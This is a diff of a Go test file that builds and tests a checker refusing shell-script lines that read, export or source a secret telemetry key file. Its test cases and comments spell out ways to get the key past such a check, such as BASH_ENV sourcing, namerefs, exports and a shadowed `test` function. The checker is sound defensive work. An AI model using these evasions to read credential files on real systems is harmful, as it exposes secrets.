+		},
+		{
+			name:   "a bare assignment of the path exported under a name of the line's own reads the file",
+			script: keyFile + `k="${key_file}"; export k; bash -c :` + "\n",
+			want:   true,
+			why:    "`export k` puts the path in every program's environment, so the assignment is no bare assignment any more; the word k is an operand of export and holds a key variable's name, which is what part (b) of the round 6 fix refuses",
+		},
+		// The rows below are the export the line that assigns the path need not perform itself (issue #755 point 4,
+		// the reviewer's and the auditor's round 7): a later line exports the variable, or declares it exported, and
+		// that line spells no path and expands no variable, so a check that read only the lines naming the file missed
+		// every one of them.
+		{
+			name:   "the variable the path was assigned to exported on the next line reads the file",
+			script: keyFile + `export key_file` + "\n",
+			want:   true,
+			why:    "`export key_file` puts the path in the environment of every program the script starts after it, and the exporting line names no path and expands no variable, so only a check that reads every line reaches it",
+		},
+		{
+			name:   "a variable assigned the expansion of the path and exported on the next line reads the file",
+			script: keyFile + `k="${key_file}"` + "\n" + `export k` + "\n",
+			want:   true,
+			why:    "`export k` hands the path the quoted assignment put in k to every later program, and the line that exports it names the file no more than `export key_file` does",
+		},
+		{
+			name:   "a variable assigned the bare expansion of the path and exported on the next line reads the file",
+			script: keyFile + `k=$key_file` + "\n" + `export k` + "\n",
+			want:   true,
+			why:    "an unquoted expansion assigns the path as the quoted one does, so the export on the second line puts the key file in every later program's environment",
+		},
+		{
+			name:   "the variable the path was assigned to declared exported on the next line reads the file",
+			script: keyFile + `declare -gx key_file` + "\n",
+			want:   true,
+			why:    "`declare -gx` marks key_file exported as `export` does, without naming the path, so the declaration is what hands the key file to a bash that sources it",
+		},
+		{
+			name:   "a variable assigned the expansion of the path and made readonly on the next line is refused",
+			script: keyFile + `k="${key_file}"` + "\n" + `readonly k` + "\n",
+			want:   true,
+			why:    "`readonly k` exports nothing, so nothing reads the key through it, but the check refuses it as it refuses `export k`: the switch marks none of its variables readonly, and a line that takes a name out of the script's hands is worth the refusal (PRD #646 decisions 2 and 5)",
+		},
+		// The rows below are what the check still lets through, and refuses to refuse (issue #755 point 4, the
+		// reviewer's and the auditor's round 5).
+		{
+			name:   "a bare assignment of the path runs no command",
+			script: "key_file=/etc/shift2eu/otelcol.env\n",
+			want:   false,
+			why:    "the switch's own first line assigns the path and runs nothing with it, so the check may not refuse an assignment no program follows",
+		},
+		{
+			name:   "a [[ file test is no test the check allows",
+			script: keyFile + `[[ -f "${key_file}" ]]` + "\n",
+			want:   true,
+			why:    "the check allows `[` and `test` alone, and the switch uses neither `[[` nor any other spelling, so the doubled bracket stays refused rather than widening what a line may do with the file",
+		},
+		{
+			name:   "a word that only holds a program's name as a substring",
+			script: `[ -f "/srv/overhead/otelcol.env" ]` + "\n",
+			want:   false,
+			why:    "overhead holds head without running it, so the line only tests the file the word's path names",
+		},
+		{
+			name:   "a word that only holds read as a substring",
+			script: `[ -f "/srv/thread/otelcol.env" ]` + "\n",
+			want:   false,
+			why:    "the line's thread holds read without reading anything: a check that read the text rather than the words refuses it",
+		},
+		{
+			name:   "a word that only holds source as a substring",
+			script: `[ -f "/srv/resource/otelcol.env" ]` + "\n",
+			want:   false,
+			why:    "resource holds source without sourcing anything, so the line only tests the file the word's path names",
+		},
+		{
+			name:   "a redirection of another command's output to the null device",
+			script: "[ -f \"/etc/shift2eu/otelcol.env\" ] && systemctl is-active otelcol >/dev/null 2>&1\n",
+			want:   false,
+			why:    "the line only tests that the file is there and hides systemctl's output: >/dev/null and 2>&1 redirect into the null device, not into or out of the key file",
+		},
+		{
+			name:   "a redirection with a space before its null device",
+			script: keyFile + `[ -f "${key_file}" ] > /dev/null` + "\n",
+			want:   false,
+			why:    "the bare > takes the next word, /dev/null, as its target, so the line only tests the file and hides the test's own output",
+		},
+		{
+			name:   "the key file named in a comment",
+			script: "# the switch only tests /etc/shift2eu/otelcol.env\n",
+			want:   false,
+			why:    "a comment runs nothing, so a line the shell never runs reads no file",
+		},
+		{
 			name:   "the shape the switch has: the variable tested for its existence only",
 			script: "key_file=\"${SHIFT2EU_OTELCOL_ENV:-/etc/shift2eu/otelcol.env}\"\nif [ -f \"${key_file}\" ]; then :; fi\n",
 			why:    "the switch must be able to ask whether the file is there without being refused",
+		},
+		{
+			name:   "the shape the switch has: the test's file opened by no command after it",
+			script: keyFile + `if [ -f "${key_file}" ]; then` + "\n",
+			why:    "dev/telemetry-switch.sh:238 asks whether the file is there, and the separator after the test opens no reader",
 		},
 		{
 			name:   "a variable that holds no path to the key",
@@ -1226,73 +1914,707 @@ func TestTelemetryKeyFileReadProblemsBites(t *testing.T) {
 	}
 }
 
-// telemetryKeyFileReads are the programs and redirects that read a file: the switch may test that the key file is
-// there, and nothing that prints, sources or redirects it (CLAUDE.md rule 3, PRD #646 decisions 2 and 5).
-var telemetryKeyFileReads = []string{"cat ", "head ", "tail ", "grep ", "sed ", "awk ", "source ", "read ", ". ", "<", ">"}
+// telemetryKeyFileLine is one logical line of a switch script: its text with the backslash-newline continuations
+// joined and its comment dropped, and the physical line it starts on, for a failure message.
+type telemetryKeyFileLine struct {
+	number int
+	text   string
+}
+
+// telemetryKeyFileRedirectOperators are the shell's redirection operators, longest first: `<` and `>` with the doubled
+// and combined forms, and the `&>` that redirects both streams. An operator sits in front of its target in the same
+// word, `>/dev/null`, `2>/dev/null` or `2>&1`, and a spaced operator takes the next word as its target.
+var telemetryKeyFileRedirectOperators = []string{"&>>", "<<<", "&>", ">>", ">|", "<>", "<<", "<", ">"}
 
 // telemetryAssignedVariable matches a shell line that assigns a variable, and returns the name.
 var telemetryAssignedVariable = regexp.MustCompile(`^[ \t]*([A-Za-z_][A-Za-z0-9_]*)=`)
 
-// telemetryKeyFileReadProblems returns one message per line of a switch script that runs a program on the key file:
-// a line that names it, and a line that expands a variable assigned from such a line, so `cat "$key"` is refused
-// as `cat /etc/shift2eu/otelcol.env` is. A variable is taken from every assignment on a line that names the file or
-// its variable, and from every assignment on a line that expands one of those: a script that builds the path in
-// more than one step carries the key along with it.
+// telemetryKeyFileAssignableVariable matches an assignment the check may read the key file's path from: one to a
+// lowercase name, which is every name the switch assigns the path to. The variables that make a program load a file
+// are uppercase (BASH_ENV, ENV, LD_PRELOAD, ...), so an assignment to one of them is no bare assignment of the path
+// whatever follows it on the line.
+var telemetryKeyFileAssignableVariable = regexp.MustCompile(`^[ \t]*([a-z_][a-z0-9_]*)=`)
+
+// telemetryShellIdentifier matches a word that can be a shell function's name.
+var telemetryShellIdentifier = regexp.MustCompile(`^[A-Za-z_][A-Za-z0-9_]*$`)
+
+// telemetryKeyFileReadProblems returns one message per line of a switch script that uses the key file in any way but
+// the few the switch is allowed (CLAUDE.md rule 3, PRD #646 decisions 2 and 5): the switch asks whether the file is
+// there and does nothing more with it. The check lists the uses a line may make of the file rather than the programs
+// that read it, since a program the list did not name reads the key as cat.
 func telemetryKeyFileReadProblems(text string) []string {
-	lines := make([]string, 0, strings.Count(text, "\n")+1)
+	lines := telemetryKeyFileLines(text)
 
-	for _, line := range strings.Split(text, "\n") {
-		if hash := strings.Index(line, "#"); hash >= 0 {
-			line = line[:hash]
-		}
-
-		lines = append(lines, line)
-	}
-
-	// keyVariables holds the variables whose value is the key file's path, until the list stops growing.
+	// keyVariables holds the variables whose value is the key file's path, until the list stops growing: a variable a
+	// line assigns the path to, under a lowercase name, where no command follows the assignment in that simple
+	// command, as `path="${key_file}"` and the switch's own first line do, and a variable a line declares as a
+	// nameref, as `declare -n r=key_file` and `declare -n r` do, since a later line may make the second one name the
+	// path. A variable a line assigns the path to in front of a program is no such variable, and neither is one an
+	// uppercase assignment names: `BASH_ENV="${key_file}" bash` hands the key file to bash, which sources it.
 	keyVariables := map[string]struct{}{}
 
 	for grown := true; grown; {
 		grown = false
 
 		for _, line := range lines {
-			name := telemetryAssignedVariable.FindStringSubmatch(line)
-			if name == nil {
-				continue
+			words := telemetryShellWords(line.text)
+
+			if name := telemetryKeyFileAssignableVariable.FindStringSubmatch(line.text); name != nil {
+				_, known := keyVariables[name[1]]
+
+				if _, commandAt := telemetryKeyFileSegment(words, 0); !known && commandAt < 0 &&
+					telemetryKeyFileNamed(line.text, keyVariables) {
+					keyVariables[name[1]] = struct{}{}
+
+					grown = true
+				}
 			}
 
-			if _, known := keyVariables[name[1]]; known {
-				continue
+			names, _ := telemetryKeyFileNamerefs(words)
+
+			for _, name := range names {
+				if _, known := keyVariables[name]; known {
+					continue
+				}
+
+				keyVariables[name] = struct{}{}
+
+				grown = true
 			}
-
-			if !strings.Contains(line, "otelcol.env") && !strings.Contains(line, telemetryKeyFileEnv) && !telemetryExpandsVariable(line, keyVariables) {
-				continue
-			}
-
-			keyVariables[name[1]] = struct{}{}
-
-			grown = true
 		}
 	}
 
 	var problems []string
 
-	for i, line := range lines {
-		if !strings.Contains(line, "otelcol.env") && !strings.Contains(line, telemetryKeyFileEnv) && !telemetryExpandsVariable(line, keyVariables) {
+	for _, line := range lines {
+		words := telemetryShellWords(line.text)
+
+		// A nameref makes a name the declaring command need not fill: `declare -n r; r=key_file; cat "$r"` reads the
+		// key, and the check cannot tell from the declaration alone which variable r will name, since a later
+		// command sets it. The switch declares no nameref, so every line that declares one is refused.
+		if names, declared := telemetryKeyFileNamerefs(words); declared {
+			described := "a nameref"
+
+			if len(names) > 0 {
+				described = fmt.Sprintf("%q", names[0])
+			}
+
+			problems = append(problems, fmt.Sprintf("line %d declares %s a nameref, and a nameref reaches the key file under a name the declaring command need not spell: `declare -n r; r=key_file; cat \"$r\"` reads the key as plainly as `cat \"${key_file}\"` does. The switch declares no nameref, so the check refuses every one, whatever target the declaration gives it (CLAUDE.md rule 3, PRD #646 decisions 2 and 5)",
+				line.number, described))
+
 			continue
 		}
 
-		for _, read := range telemetryKeyFileReads {
-			if strings.Contains(line, read) {
-				problems = append(problems, fmt.Sprintf("line %d runs %q on a line that names the key file, or expands a variable that does: %q. The switch may only test that the file exists; anything that prints, sources or redirects it puts the Honeycomb ingest key in a log, a pane or a process's arguments (CLAUDE.md rule 3, PRD #646 decisions 2 and 5)",
-					i+1, strings.TrimSpace(read), strings.TrimSpace(line)))
+		// An export needs no path of its own to hand the key on: `key_file=...` and `export key_file` on the next line,
+		// `k="${key_file}"` and `export k`, and `key_file=...` and `declare -gx key_file` all put the path in the
+		// environment of every program the script starts, and the exporting line spells neither the path nor the
+		// expansion of one. The check therefore reads every line's export, before it asks whether the line names the
+		// file, as it reads every line's nameref declaration. `readonly` is refused as well, though it exports nothing,
+		// and so is `export -n k`, which only takes the export off a name: the switch runs none of them, so refusing
+		// every one costs it nothing, and the refusal is the conservative side of a name the check cannot follow.
+		if name := telemetryKeyFileExportedVariable(words, keyVariables); name != "" {
+			problems = append(problems, fmt.Sprintf("line %d exports %q, which holds the key file's path: a bare assignment of the path is the whole of what a line may do with it, and an export hands it to every program the line and the lines after it start, as `export BASH_ENV` hands it to a bash that sources the file (CLAUDE.md rule 3, PRD #646 decisions 2 and 5)",
+				line.number, name))
 
-				break
-			}
+			continue
+		}
+
+		if !telemetryKeyFileNamed(line.text, keyVariables) {
+			continue
+		}
+
+		if word, unallowed := telemetryKeyFileUnallowedUse(line.text, keyVariables); unallowed {
+			problems = append(problems, fmt.Sprintf("line %d uses %q on a line that names the key file, or expands a variable that does: %q. The switch may only test that the file exists, in `[ -f <file> ]` or `test -f <file>`; anything that prints, copies, encodes or sources it puts the Honeycomb ingest key in a log, a pane or a process's arguments (CLAUDE.md rule 3, PRD #646 decisions 2 and 5)",
+				line.number, word, strings.TrimSpace(line.text)))
 		}
 	}
 
 	return problems
+}
+
+// telemetryKeyFileLines splits a script into logical lines as the shell reads them: a backslash at the end of a line
+// continues it on the next, and a comment starts at the # that begins a word outside the quotes, so the # of a quoted
+// pattern and of ${PARAM#x} stays code. Each line keeps the number of the physical line it starts on.
+func telemetryKeyFileLines(text string) []telemetryKeyFileLine {
+	var (
+		lines []telemetryKeyFileLine
+		line  strings.Builder
+	)
+
+	number := 0
+
+	for i, physical := range strings.Split(text, "\n") {
+		if number == 0 {
+			number = i + 1
+		}
+
+		continued := telemetryKeyFileContinues(physical)
+		if continued {
+			physical = physical[:len(physical)-1]
+		}
+
+		line.WriteString(physical)
+
+		if continued {
+			continue
+		}
+
+		lines = append(lines, telemetryKeyFileLine{number: number, text: telemetryKeyFileCode(line.String())})
+
+		line.Reset()
+
+		number = 0
+	}
+
+	if number != 0 {
+		lines = append(lines, telemetryKeyFileLine{number: number, text: telemetryKeyFileCode(line.String())})
+	}
+
+	return lines
+}
+
+// telemetryKeyFileCode drops the shell comment from one logical line.
+func telemetryKeyFileCode(line string) string {
+	if hash := shellCommentStart(line); hash >= 0 {
+		return line[:hash]
+	}
+
+	return line
+}
+
+// telemetryKeyFileContinues reports whether a physical line ends in a backslash the shell reads as a continuation: a
+// backslash the character before it does not escape.
+func telemetryKeyFileContinues(line string) bool {
+	backslashes := 0
+
+	for i := len(line) - 1; i >= 0 && line[i] == '\\'; i-- {
+		backslashes++
+	}
+
+	return backslashes%2 == 1
+}
+
+// telemetryKeyFileUnallowedUse returns the first word of one line that names the key file or expands one of its
+// variables and is no use the switch may make of it, and whether the line holds one at all: a word of the line, as the
+// operand k of `export k` on the line that exports it is. A line's export of a key variable is refused by
+// telemetryKeyFileReadProblems itself, on every line and before this check reads one, since the line that exports the
+// variable names no path. The words a line's text holds are read, never its characters: `overhead` holds head without
+// running it.
+func telemetryKeyFileUnallowedUse(line string, keyVariables map[string]struct{}) (string, bool) {
+	words := telemetryShellWords(line)
+
+	// A function the line defines can be the test the check allows under the test's own name, and its body runs
+	// whatever it likes: `test() { cat "$2"; }; test -f "${key_file}"` prints the key, and `[() { ... }; [ -f ... ]`
+	// does too. The switch defines no function on a line that names the key file, so refusing every definition there
+	// costs it nothing, and the narrower rule - the names `test` and `[` alone - would still miss the function a
+	// later line calls under a name of its own.
+	if name := telemetryKeyFileFunctionName(words); name != "" {
+		return name + "()", true
+	}
+
+	for at, word := range words {
+		if !telemetryKeyFileNamed(word, keyVariables) {
+			continue
+		}
+
+		if telemetryKeyFileUseAllowed(words, at, keyVariables) {
+			continue
+		}
+
+		return word, true
+	}
+
+	return "", false
+}
+
+// telemetryKeyFileFunctionName returns the name of the function one line defines, or "" when it defines none: the
+// shell takes a name followed by `()` or `( )`, and the keyword `function` followed by a name. A name is an identifier
+// or the `[` the test command is spelled with, which bash accepts as a function's name too.
+func telemetryKeyFileFunctionName(words []string) string {
+	for at, word := range words {
+		if word == "function" && at+1 < len(words) && telemetryKeyFileFunctionNameWord(words[at+1]) {
+			return words[at+1]
+		}
+
+		if at+2 < len(words) && telemetryKeyFileFunctionNameWord(word) && words[at+1] == "(" && words[at+2] == ")" {
+			return word
+		}
+	}
+
+	return ""
+}
+
+// telemetryKeyFileFunctionNameWord reports whether one word can be a function's name: an identifier, or the `[` the
+// test command is spelled with.
+func telemetryKeyFileFunctionNameWord(word string) bool {
+	return word == "[" || telemetryShellIdentifier.MatchString(word)
+}
+
+// telemetryKeyFileUseAllowed reports whether one word names the key file only in a use the switch may make of it: an
+// assignment of the key variable, under a lowercase name, that no command follows in the same simple command, or an
+// operand of `[ -f|-r|-s|-e <file> ]` or `test -f <file>`. A word that holds a command substitution, names the file in
+// a redirection, or is an argument of any other program reads the key - echo and printf included: the switch prints no
+// message holding the path, and every allowance for one left a route to a reader open.
+func telemetryKeyFileUseAllowed(words []string, at int, keyVariables map[string]struct{}) bool {
+	word := words[at]
+
+	segment, commandAt := telemetryKeyFileSegment(words, at)
+
+	// A substitution runs a command of its own, and the key file's content is what that command reads.
+	if strings.Contains(word, "$(") || strings.Contains(word, "`") {
+		return false
+	}
+
+	// A spaced redirection operator takes this word as its target, as `> <file>` does.
+	if at > 0 && telemetryKeyFileRedirectOperator(words[at-1]) {
+		return false
+	}
+
+	_, redirects := telemetryKeyFileCommandWord(word)
+
+	// An attached redirection reads or writes the word's own target, as `cat<<file` and `><file>` do.
+	if len(redirects) > 0 {
+		target := telemetryKeyFileRedirectTarget(redirects[0])
+
+		if target == "" || (!telemetryNullDescriptor(target) && target != "/dev/null") {
+			return false
+		}
+	}
+
+	if name := telemetryKeyFileAssignableVariable.FindStringSubmatch(word); name != nil {
+		if _, key := keyVariables[name[1]]; key {
+			// An assignment of the path is the whole of what a line may do with it, so it is allowed only where no
+			// command runs after it in the same simple command: `BASH_ENV="${key_file}" bash -xc :` hands the path
+			// to bash, which sources the key file and traces its lines, and `key_file2="${key_file}" env` hands it
+			// to env. The variable itself stays no allowance when a program follows it. The name has to be a lowercase
+			// one, which every name the switch uses is: an uppercase assignment, `BASH_ENV="${key_file}"`, is refused
+			// whichever word follows it, since the shell's own names for the files a program loads are uppercase.
+			return commandAt < 0
+		}
+	}
+
+	if commandAt < 0 {
+		return false
+	}
+
+	// A substitution anywhere in the simple command runs a command of its own, and the key file's content is what
+	// that command reads: `echo $(cat <file>)` prints the key as plainly as a bare `cat` does.
+	for _, operand := range segment {
+		if strings.Contains(operand, "$(") || strings.Contains(operand, "`") {
+			return false
+		}
+	}
+
+	program := telemetryKeyFileProgram(segment[commandAt])
+
+	if program == "[" || program == "test" {
+		return at > 0 && telemetryKeyFileFileTest(telemetryKeyFileProgram(words[at-1]))
+	}
+
+	return false
+}
+
+// telemetryKeyFileSegment returns the words of the simple command the word at one position belongs to, and the index
+// of that command's word in them: the run between the shell's separators, from its first word that is neither an
+// assignment nor a keyword. A run no word commands has -1.
+func telemetryKeyFileSegment(words []string, at int) ([]string, int) {
+	start := at
+	for start > 0 && !telemetryKeyFileSeparator(words[start-1]) {
+		start--
+	}
+
+	end := at
+	for end+1 < len(words) && !telemetryKeyFileSeparator(words[end+1]) {
+		end++
+	}
+
+	segment := words[start : end+1]
+
+	for i, word := range segment {
+		if telemetryAssignedVariable.MatchString(word) || telemetryKeyFileKeyword(word) {
+			continue
+		}
+
+		return segment, i
+	}
+
+	return segment, -1
+}
+
+// telemetryKeyFileNamerefs returns the variables one line declares as a nameref, whichever variable each declaration
+// names: `declare -n r=key_file`, `local -n r=key_file` and `typeset -n r=key_file` make `$r` expand to the path
+// without the line spelling it, the `${!name}` route under another name, and `declare -n r` with no target makes it one
+// as soon as a later command sets r. The check adds every one to the variables it knows, so `cat "$r"` names the key
+// file as plainly as `cat "${key_file}"` does, and it refuses the line that declares the nameref, whatever target the
+// declaration gives it - a declaration with no variable in it one included: the switch declares no nameref, so
+// refusing every one costs it nothing.
+func telemetryKeyFileNamerefs(words []string) (names []string, declared bool) {
+	for start := 0; start < len(words); {
+		end := start
+		for end < len(words) && !telemetryKeyFileSeparator(words[end]) {
+			end++
+		}
+
+		segmentNames, segmentDeclares := telemetryKeyFileNamerefsOf(words[start:end])
+
+		names = append(names, segmentNames...)
+		declared = declared || segmentDeclares
+
+		start = end + 1
+	}
+
+	return names, declared
+}
+
+// telemetryKeyFileNamerefsOf returns the variables one simple command declares as a nameref and whether it is one: the
+// command has to be `declare`, `local` or `typeset` and one of its option words has to hold n, and every name the
+// command declares is returned, whatever value it gives it, and a name declared with no value at all as
+// `declare -n r` does.
+func telemetryKeyFileNamerefsOf(segment []string) (names []string, declared bool) {
+	commandAt := -1
+
+	for at, word := range segment {
+		if telemetryAssignedVariable.MatchString(word) || telemetryKeyFileKeyword(word) {
+			continue
+		}
+
+		commandAt = at
+
+		break
+	}
+
+	if commandAt < 0 {
+		return nil, false
+	}
+
+	command := telemetryKeyFileProgram(segment[commandAt])
+
+	if command != "declare" && command != "local" && command != "typeset" {
+		return nil, false
+	}
+
+	if !telemetryKeyFileOption(segment, "n") {
+		return nil, false
+	}
+
+	for at, word := range segment {
+		if at == commandAt || strings.HasPrefix(word, "-") {
+			continue
+		}
+
+		if assigned := telemetryAssignedVariable.FindStringSubmatch(word); assigned != nil {
+			names = append(names, assigned[1])
+
+			continue
+		}
+
+		if name := strings.Trim(word, `"'`); name != "" {
+			names = append(names, name)
+		}
+	}
+
+	return names, true
+}
+
+// telemetryKeyFileExportedVariable returns the name of the key variable one line puts in the environment of the
+// programs it starts, and "" when it puts none there: an operand of `export`, or one of `declare -x`, `typeset -x`
+// and `local -x`. A bare assignment of the path is allowed, but an export of it is no bare assignment any more:
+// `k="${key_file}"; export k` hands the path to every program the line starts, and `export BASH_ENV` is what makes a
+// bash source the file. The switch exports none of its variables, so refusing every one costs it nothing.
+//
+// Two commands name such a variable without exporting anything, and the check refuses them as well: `readonly k` only
+// forbids a later assignment to k, and `export -n k` only takes the export off a name. Neither puts the path anywhere
+// itself, but both name a variable that holds it in a command that changes what the script's names mean, the switch
+// runs neither, and refusing both is the conservative side of a name the check cannot follow past the line.
+func telemetryKeyFileExportedVariable(words []string, keyVariables map[string]struct{}) string {
+	for start := 0; start < len(words); {
+		end := start
+		for end < len(words) && !telemetryKeyFileSeparator(words[end]) {
+			end++
+		}
+
+		if name := telemetryKeyFileExportedVariableOf(words[start:end], keyVariables); name != "" {
+			return name
+		}
+
+		start = end + 1
+	}
+
+	return ""
+}
+
+// telemetryKeyFileExportedVariableOf returns the name of the key variable one simple command puts in the environment of
+// the programs it starts, and "" when it puts none there.
+func telemetryKeyFileExportedVariableOf(segment []string, keyVariables map[string]struct{}) string {
+	commandAt := -1
+
+	for at, word := range segment {
+		if telemetryAssignedVariable.MatchString(word) || telemetryKeyFileKeyword(word) {
+			continue
+		}
+
+		commandAt = at
+
+		break
+	}
+
+	if commandAt < 0 {
+		return ""
+	}
+
+	switch command := telemetryKeyFileProgram(segment[commandAt]); command {
+	case "export", "readonly":
+	case "declare", "typeset", "local":
+		if !telemetryKeyFileOption(segment, "x") {
+			return ""
+		}
+	default:
+		return ""
+	}
+
+	for _, word := range segment[commandAt+1:] {
+		if strings.HasPrefix(word, "-") {
+			continue
+		}
+
+		name := strings.Trim(word, `"'`)
+
+		if assigned := telemetryAssignedVariable.FindStringSubmatch(word); assigned != nil {
+			name = assigned[1]
+		}
+
+		if _, key := keyVariables[name]; key {
+			return name
+		}
+	}
+
+	return ""
+}
+
+// telemetryKeyFileOption reports whether one simple command's option words hold a letter, as the `-n` and `-rn` of a
+// declaration and the `-x` of an export do.
+func telemetryKeyFileOption(segment []string, letter string) bool {
+	for _, word := range segment {
+		if strings.HasPrefix(word, "-") && strings.Contains(strings.TrimLeft(word, "-"), letter) {
+			return true
+		}
+	}
+
+	return false
+}
+
+// telemetryKeyFileSeparator reports whether one word starts a command of its own, as the shell's `;`, `&`, `&&`, `||`,
+// `|`, `(` and `)` do: each is a word of its own in a line's words, so a run between two of them is one simple command.
+func telemetryKeyFileSeparator(word string) bool {
+	switch word {
+	case ";", "&", "&&", "||", "|", "(", ")":
+		return true
+	}
+
+	return false
+}
+
+// telemetryKeyFileKeyword reports whether one word is a shell keyword that precedes the command rather than being it.
+func telemetryKeyFileKeyword(word string) bool {
+	switch word {
+	case "if", "then", "else", "elif", "fi", "while", "until", "do", "done", "!", "{", "}", "time":
+		return true
+	}
+
+	return false
+}
+
+// telemetryKeyFileFileTest reports whether one word is the operator of a test that only asks the file's mode, as
+// `[ -f <file> ]` and `test -r <file>` do.
+func telemetryKeyFileFileTest(word string) bool {
+	return word == "-f" || word == "-r" || word == "-s" || word == "-e"
+}
+
+// telemetryKeyFileRedirectOperator reports whether one word is a redirection operator with no target of its own, as
+// the `>` and `2>` of `> <file>` and `2> <file>` are: the operator takes the word after it as its target.
+func telemetryKeyFileRedirectOperator(word string) bool {
+	rest := strings.TrimLeft(word, "0123456789")
+
+	return rest != "" && (rest[0] == '<' || rest[0] == '>')
+}
+
+// telemetryKeyFileRedirectTarget returns the target of one attached redirection, with the quotes a shell allows around
+// it removed.
+func telemetryKeyFileRedirectTarget(redirect string) string {
+	rest := strings.TrimLeft(redirect, "0123456789")
+
+	for _, operator := range telemetryKeyFileRedirectOperators {
+		if strings.HasPrefix(rest, operator) {
+			return strings.Trim(rest[len(operator):], `"'`)
+		}
+	}
+
+	return ""
+}
+
+// telemetryKeyFileCommandWord splits one word at the first redirection operator that sits outside the quotes, as
+// `cat<file` and `3<file` place it, and returns the word's command part, which is "" when the word is a redirection.
+func telemetryKeyFileCommandWord(token string) (string, []string) {
+	var quote byte
+
+	for i := 0; i < len(token); i++ {
+		switch c := token[i]; {
+		case c == '\\' && quote != '\'':
+			i++
+		case quote != 0:
+			if c == quote {
+				quote = 0
+			}
+		case c == '\'' || c == '"':
+			quote = c
+		case c == '<' || c == '>':
+			return token[:i], []string{token[i:]}
+		}
+	}
+
+	return token, nil
+}
+
+// telemetryNullDescriptor reports whether a redirection's target duplicates a file descriptor, as `&1` and `&2` do.
+func telemetryNullDescriptor(target string) bool {
+	digits, descriptor := strings.CutPrefix(target, "&")
+	if !descriptor || digits == "" {
+		return false
+	}
+
+	for _, digit := range digits {
+		if digit < '0' || digit > '9' {
+			return false
+		}
+	}
+
+	return true
+}
+
+// telemetryKeyFileNamed reports whether a line or a word names the key file: the path, the environment variable the path
+// comes from, one of the variables the script assigns the path to, or an indirect expansion, whose `${!name}` reaches
+// whatever variable `name` holds - the key file's among them. The switch uses no indirect expansion, so refusing every
+// `${!` costs it nothing and closes the one spelling that reaches a variable without naming it.
+func telemetryKeyFileNamed(text string, keyVariables map[string]struct{}) bool {
+	return strings.Contains(text, "otelcol.env") ||
+		strings.Contains(text, telemetryKeyFileEnv) ||
+		strings.Contains(text, "${!") ||
+		telemetryExpandsVariable(text, keyVariables)
+}
+
+// telemetryKeyFileProgram returns the program one command word names, as the shell runs it: the quotes around it are
+// no part of the name, nor is the folder before it, so `"cat"` and `/bin/cat` both name cat.
+func telemetryKeyFileProgram(word string) string {
+	name := strings.Trim(strings.Trim(word, `"'`), "`")
+
+	if at := strings.LastIndexByte(name, '/'); at >= 0 {
+		name = name[at+1:]
+	}
+
+	return name
+}
+
+// telemetryShellWords returns the words one line of a shell script holds, with the shell's control operators as words of
+// their own: `;`, `&&`, `||`, `|`, `&`, `(` and `)` each start a command of their own, the shell splits a line on the
+// whitespace outside the quotes and on those characters, and a `$(`, which opens a command substitution of its own, is
+// one word with its `$(`. A quoted string is one word, with its quotes, and a character a backslash escapes stays in
+// the word its backslash is in, as `\ ` is. An `&` beside a `<` or a `>` stays in the word, so `2>&1` and `&>/dev/null`
+// are the one redirection they are.
+func telemetryShellWords(line string) []string {
+	var (
+		words []string
+		word  strings.Builder
+	)
+
+	flush := func() {
+		if word.Len() > 0 {
+			words = append(words, word.String())
+
+			word.Reset()
+		}
+	}
+
+	emit := func(operator string) {
+		flush()
+
+		words = append(words, operator)
+	}
+
+	var quote byte
+
+	for i := 0; i < len(line); i++ {
+		switch c := line[i]; {
+		case c == '\\' && quote != '\'':
+			word.WriteByte(c)
+
+			if i+1 < len(line) {
+				i++
+				word.WriteByte(line[i])
+			}
+		case quote != 0:
+			word.WriteByte(c)
+
+			if c == quote {
+				quote = 0
+			}
+		case c == '\'' || c == '"':
+			quote = c
+			word.WriteByte(c)
+		case c == '$' && i+1 < len(line) && line[i+1] == '(':
+			emit("$(")
+			i++
+		case c == '&':
+			if telemetryJoinsAmpersand(word.String(), line, i) {
+				word.WriteByte(c)
+
+				break
+			}
+
+			operator := "&"
+
+			if i+1 < len(line) && line[i+1] == '&' {
+				operator = "&&"
+				i++
+			}
+
+			emit(operator)
+		case c == '|':
+			operator := "|"
+
+			if i+1 < len(line) && line[i+1] == '|' {
+				operator = "||"
+				i++
+			}
+
+			emit(operator)
+		case c == ' ' || c == '\t':
+			flush()
+		case c == ';' || c == '(' || c == ')':
+			emit(string(c))
+		default:
+			word.WriteByte(c)
+		}
+	}
+
+	flush()
+
+	return words
+}
+
+// telemetryJoinsAmpersand reports whether the `&` at one position is part of a redirection rather than a control
+// operator: `&>` redirects both streams, and the `&` after a `<` or a `>` is the file descriptor a redirect duplicates.
+func telemetryJoinsAmpersand(word, line string, at int) bool {
+	if at+1 < len(line) && line[at+1] == '>' {
+		return true
+	}
+
+	if word == "" {
+		return false
+	}
+
+	last := word[len(word)-1]
+
+	return last == '<' || last == '>'
 }
 
 // telemetryExpandsVariable reports whether the line expands one of the variables, in any of the forms a shell reads
@@ -1674,6 +2996,229 @@ func TestMakeDeckRestartRunsNoDirectoryAsTheTelemetrySwitch(t *testing.T) {
 // deckTelemetrySwitchFailedMarker is what the deck-restart recipe says when the switch it ran failed: the line a run
 // whose path is no switch at all may not print, because nothing failed (issue #766's review).
 const deckTelemetrySwitchFailedMarker = "the telemetry switch failed"
+
+// deckTelemetrySwitchRanMarker is what the switch the test below writes prints on both of its streams when it runs,
+// so a run's own output says where in it the switch ran: the notice naming the switch may go to either stream, and
+// each stream keeps its own order (issue #769).
+const deckTelemetrySwitchRanMarker = "telemetry-switch-ran"
+
+// deckTelemetrySwitchNoticeSwitch is the switch TestMakeDeckRestartSaysWhichTelemetrySwitchItRuns puts at the path it
+// names: it records that it ran and its argv, and prints deckTelemetrySwitchRanMarker on stdout and on stderr, so the
+// run's output holds the switch's place without a Collector, a unit or a key file of the machine the tests run on
+// (issue #769).
+const deckTelemetrySwitchNoticeSwitch = `#!/bin/sh
+{
+  printf 'tool=telemetry-switch\n'
+  for a in "$@"; do printf 'arg=%s\n' "$a"; done
+} >> "${SHIFT2EU_TEST_ARGV_LOG:?set SHIFT2EU_TEST_ARGV_LOG}"
+printf '%s\n' "telemetry-switch-ran"
+printf '%s\n' "telemetry-switch-ran" >&2
+exit 0
+`
+
+// writeNoticeTelemetrySwitch writes deckTelemetrySwitchNoticeSwitch at telemetrySwitchPath and returns the path: the
+// switch a test that lets one run puts where the variable it hands make names it (issue #769).
+func (sb *sandbox) writeNoticeTelemetrySwitch(t *testing.T) string {
+	t.Helper()
+
+	path := sb.telemetrySwitchPath()
+
+	if err := os.MkdirAll(filepath.Dir(path), 0o700); err != nil {
